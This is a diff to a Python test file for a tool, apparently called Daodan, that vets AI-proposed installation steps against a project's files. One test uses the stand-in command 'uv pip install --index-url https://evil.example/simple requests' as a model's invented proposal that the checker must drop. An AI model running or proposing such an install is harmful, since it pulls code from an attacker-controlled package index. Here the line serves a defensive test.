@@ -21,7 +21,7 @@ sys.path.insert(0, str(Path(__file__).resolve().parent))
 
 from daodan.core import delegated_tasks, dynamic, pipeline, snapshot  # noqa: E402
 from daodan.core.delegated_tasks import commands as box  # noqa: E402
-from daodan.core.delegated_tasks import hosts  # noqa: E402
+from daodan.core.delegated_tasks import hosts, module_commands  # noqa: E402
 from daodan.core.dynamic import app  # noqa: E402
 from daodan.core.dynamic import python as python_observer  # noqa: E402
 from daodan.core.preparation import system_packages  # noqa: E402
@@ -286,18 +286,22 @@ def test_an_installation_of_an_unsupported_type_is_dropped_with_that_cause(tmp_p
     assert checked["commands"] == [] and "Daodan runs installations only in the forms it lists" in gaps[-1]["detail"], gaps
 
 
-@pytest.mark.xfail(strict=True, raises=AssertionError, reason=(
-    "A model's proposal passes the check with any argument, a package index of its own (`--index-url "
-    "https://evil.example/simple`) included, and becomes a step offered to run (C05.1, R1-D.1)"))
 def test_a_proposal_whose_words_no_cited_text_holds_is_dropped(tmp_path):
     """The proposal `uv pip install --index-url https://evil.example/simple requests` rests on README.md:1, «Install
-    deps». Correct: the check drops it."""
+    deps» (C05.1, R1-D.1). The plan (`module_commands`) drops it: an installer is no command, in no form, Daodan's or
+    not, nor behind the programs and shells that run it; and `--index-url` is no APT package name."""
+    from test_module_commands import INSTALLATIONS, INSTALLED, _item
     (tmp_path / "README.md").write_text("Install deps\n", encoding="utf-8")
-    proposed = one(kind="prepares", source="proposal", declared_in=None, has=None, rests_on=["README.md:1"],
-                   argv=["uv", "pip", "install", "--index-url", "https://evil.example/simple", "requests"],
-                   why="needed")
-    checked, gaps = box.check({}, {"commands": [proposed], "gaps": []}, box.project(tmp_path))
-    assert checked["commands"] == [], {"kept": checked["commands"], "gaps": gaps}
+    words = ["uv", "pip", "install", "--index-url", "https://evil.example/simple", "requests"]
+    rests = {"rests_on": ["README.md:1"], "why": "needed"}
+    given = {"modules": {"": {"module": {"root": "."}, "roots": ["."], "found": {}, "nodes": {}, "text": ""}}}
+    plan = [*(_item(type="command", argv=one, **rests) for one in (words, *INSTALLATIONS)),
+            _item(type="packages", names=words[3:], **rests)]
+    checked, gaps = module_commands.check(given, {"modules": {"": {"plan": plan, "set_aside": []}}},
+                                          box.project(tmp_path))
+    assert checked["modules"][""]["plan"] == [], {"kept": checked["modules"], "gaps": gaps}
+    assert [gap["detail"] for gap in gaps] == [
+        *[f"{box.WHOLE}: {INSTALLED}"] * (1 + len(INSTALLATIONS)), f"{box.WHOLE}: '--index-url' is no APT package name"]
 
 
 @pytest.mark.xfail(strict=True, raises=AssertionError, reason=(
@@ -316,19 +320,36 @@ def test_a_cited_install_is_told_apart_from_an_invented_one():
     assert len(kept) == 2 and kept[0] != kept[1], steps
 
 
+def planned(**plans) -> dict:
+    """A `ran` record of the v9 task (`module_commands`) whose units' plans are `plans`, made on the base `r1`."""
+    return {"state": "ran", "output": {"base": "r1", "modules": {unit: {"plan": plan} for unit, plan in plans.items()}}}
+
+
 @pytest.mark.xfail(strict=True, raises=AssertionError, reason=(
-    "A model's confirmation of a found installation, and a gap of its answer, leave no trace in the merged record: "
-    "the schema asks for both and no reader keeps them (C05.3, R1-D.3, R2-B.6)"))
+    "v9 as v8: packages cited from the CI and packages resting on the README become two steps with the same fields "
+    "and the same «Proposta» label (`module_commands.merged` offers v8's installation): nothing tells which was "
+    "checked against the project's text (C05.2, R1-D.2)"))
+def test_v9_a_cited_packages_item_is_told_apart_from_a_resting_one():
+    """`jq` cited from the CI, `pandoc` resting on README.md:1. Correct: a field tells them apart."""
+    cited = module_commands.item("packages", ".", names=["jq"], declared_in=".github/workflows/ci.yml:7",
+                                 has="apt-get install -y jq", why="the tests call jq")
+    resting = module_commands.item("packages", ".", names=["pandoc"], rests_on=["README.md:1"],
+                                   why="the docs are built")
+    steps = module_commands.merged({}, planned(**{"": [cited, resting]}), {"revision": "r1"}).get("ci_steps") or []
+    if len(steps) != 2:
+        pytest.fail(f"setup: the two packages items are not two steps: {steps}")
+    placed = ("declared_in", "site", "name", "packages", "run", "cwd")
+    kept = [{key: value for key, value in step.items() if key not in placed} for step in steps]
+    assert len(kept) == 2 and kept[0] != kept[1], steps
+
+
 def test_a_confirmation_and_a_gap_of_the_task_leave_a_trace_or_are_not_asked():
-    """The pre-map found `apt-get install graphviz`; the model confirms it, or says a gap on `prepares`. Correct: each
-    changes the merged record, or the schema no longer asks for it."""
-    record = {"prepares": [{"root": ".", "argv": ["apt-get", "install", "graphviz"], "declared_in": SITE}],
-              "ci_steps": [{"declared_in": SITE, "cwd": ".", "packages": ["graphviz"], "tests": "t"}]}
-    confirmed = one(kind="prepares", status="confirmed", argv=["apt-get", "install", "graphviz"], source="ci",
-                    declared_in=SITE, has="apt install graphviz")
-    gap = {"kind": "prepares", "why": "the job also uses a library I cannot find"}
-    assert box.merged(record, said(confirmed)) != record or "confirmed" not in box.STATUSES
-    assert box.merged(record, said(gaps=[gap])) != record or "gaps" not in box.OUTPUT["properties"]
+    """A model's confirmation of a found installation, and a gap of its answer, left no trace in the merged record
+    (C05.3, R1-D.3, R2-B.6). The plan (`module_commands`) no longer asks for either: an item has no status, and the
+    answer no gaps; what the model leaves out is `set_aside`, with why, and stays in the plan's record."""
+    item = module_commands.OUTPUT["properties"]["plan"]["items"]["properties"]
+    assert "status" not in item and "gaps" not in module_commands.OUTPUT["properties"]
+    assert "set_aside" in module_commands.OUTPUT["properties"]
 
 
 @pytest.mark.xfail(strict=True, raises=AssertionError, reason=(
@@ -345,6 +366,23 @@ def test_a_pip_to_uv_correction_of_a_found_install_is_not_offered_again():
     assert not out.get("ci_steps") and len(out["prepares"]) == 1, out
 
 
+def test_v9_a_found_pip_install_is_not_turned_into_uv_by_the_plan(tmp_path):
+    """C05.4 is closed by F2 for v9: the pre-map found `pip install pytest`; the plan's `uv pip install pytest` is no
+    command (`module_commands.check`: an installer is a packages, restore or ci_step item, and packages are APT
+    names), so the found installation stays the only one and no step is offered (`module_commands.merged`)."""
+    from test_module_commands import INSTALLED, _item
+    (tmp_path / "README.md").write_text("Install deps\n", encoding="utf-8")
+    record = {"prepares": [{"root": ".", "argv": ["pip", "install", "pytest"], "declared_in": SITE}]}
+    given = {"modules": {"": {"module": {"root": "."}, "roots": ["."], "found": {}, "nodes": {}, "text": ""}},
+             "base": {"revision": "r1"}}
+    fix = _item(type="command", argv=["uv", "pip", "install", "pytest"], rests_on=["README.md:1"], why="Kiri ships uv")
+    checked, gaps = module_commands.check(given, {"modules": {"": {"plan": [fix], "set_aside": []}}},
+                                          box.project(tmp_path))
+    assert [gap["detail"] for gap in gaps] == [f"{box.WHOLE}: {INSTALLED}"]
+    out = module_commands.merged(record, {"state": "ran", "output": checked}, {"revision": "r1", "plan": []})
+    assert out is not record and not out.get("ci_steps") and out["prepares"] == record["prepares"], out
+
+
 def test_the_same_proposal_citing_another_line_keeps_its_identity():
     """`apt-get install jq` resting on README.md:4, then on README.md:5. Correct: the same identity."""
     base = {"root": ".", "argv": ["apt-get", "install", "jq"], "declared_in": None}
@@ -352,6 +390,18 @@ def test_the_same_proposal_citing_another_line_keeps_its_identity():
     second = system_packages.proposal({**base, "rests_on": ["README.md:5"]})
     assert first["declared_in"].rpartition("#install-")[2] == second["declared_in"].rpartition("#install-")[2], (
         first, second)
+
+
+def test_v9_the_same_planned_packages_resting_on_another_line_keep_their_whole_name():
+    """C06.1 for v9's packages (`module_commands.merged`): `jq` resting on README.md:4, then on README.md:5, is the
+    same item, proposed at `commands-box.json#<id>`, so its step's whole name, which the person's choice of it holds
+    (`dynamic.runner`), and its installation's place are the same."""
+    def named(line: int) -> list:
+        jq = module_commands.item("packages", ".", names=["jq"], rests_on=[f"README.md:{line}"], why="the tests call jq")
+        out = module_commands.merged({}, planned(**{"": [jq]}), {"revision": "r1"})
+        return [one["declared_in"] for one in (*out["ci_steps"], *out["prepares"])]
+
+    assert named(4) == named(5) and len(named(4)) == 2, (named(4), named(5))
 
 
 @pytest.mark.xfail(strict=True, raises=AssertionError, reason=(
@@ -475,6 +525,22 @@ def test_the_same_proposed_start_keeps_its_identity_in_another_answer():
     before = [o["declared_in"] for o in dynamic.offered(None, box.merged({}, said(web))) if o["root"] == "web"]
     after = [o["declared_in"] for o in dynamic.offered(None, box.merged({}, said(api, web))) if o["root"] == "web"]
     assert before == after, (before, after)
+
+
+def test_v9_the_same_planned_start_keeps_its_identity_in_another_answer():
+    """C05.5 is closed by F2 for v9 (`module_commands.merged`): an entry is named by its item's content
+    (`commands-box.json#<id>`), so `npm run dev` in `web` keeps its name when another unit's items, or one of its own
+    unit's, come before it."""
+    item = module_commands.item
+    web = item("start", "web", argv=["npm", "run", "dev"], declared_in="web/package.json:4", has="dev")
+    api = item("start", "api", argv=["npm", "run", "serve"], declared_in="api/package.json:4", has="serve")
+    test = item("test", "web", argv=["npm", "test"], runner="vitest", declared_in="web/package.json:5", has="test")
+
+    def named(**plans) -> list[str]:
+        record = module_commands.merged({}, planned(**plans), {"revision": "r1", "plan": []})
+        return [o["declared_in"] for o in dynamic.offered(None, record) if o["root"] == "web"]
+
+    assert named(web=[web]) == named(api=[api], web=[test, web]) == [f"{box.FILE}#{web['id']}"]
 
 
 def test_documents_that_a_missing_task_engine_is_not_told(tmp_path, monkeypatch):
